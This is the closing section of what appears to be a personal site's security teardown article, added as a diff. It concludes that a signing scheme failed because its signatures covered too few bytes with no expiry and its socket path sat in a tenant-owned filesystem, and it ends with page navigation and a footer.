+      <p>Every individual piece of this design is defensible: per-boot keys, verify-only guest
+          material, request signatures, a unix socket for local IPC. The failure lives in the
+          composition. A strong primitive applied to a weak message over a hijackable channel
+          produces a control that authenticates the wrong thing completely correctly. The
+          signature bound 53 bytes and an eternity; the channel trusted a name in a filesystem
+          the tenant owned. Security design is not the sum of its primitives. It is what the
+          primitives bind to, and for how long.</p>
+
+      <p><a href="../articles.html">Back to all articles</a></p>
+    </main>
+
+    <aside class="sidebar right-sidebar">
+      <a href="../articles.html">All articles</a>
+      <p>Security teardowns: trust boundaries, socket auth, signature binding, replay.</p>
+    </aside>
+
+    <footer>
+      <p>Last updated: December 2026. This site is maintained by Anurag.</p>
+    </footer>
+  </div>
+
+</body>
+
+</html>
